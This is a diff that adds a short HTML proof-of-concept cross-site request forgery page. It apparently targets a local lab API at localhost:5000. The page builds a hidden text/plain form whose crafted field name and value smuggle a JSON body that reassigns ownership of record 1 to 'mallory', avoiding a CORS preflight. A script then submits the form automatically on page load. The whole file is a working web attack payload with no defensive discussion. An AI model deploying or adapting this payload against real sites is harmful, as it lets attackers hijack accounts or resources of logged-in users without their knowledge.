@@ -1,0 +1,5 @@
+<!-- Patterns 1+3: text/plain "simple" form carrying JSON; no preflight -->
+<form id="f" action="http://localhost:5000/api/change_owner" method="POST" enctype="text/plain">
+  <input name='{"id":"1","owner":"mallory","pad":"' value='"}'>
+</form>
+<script>document.getElementById("f").submit()</script>
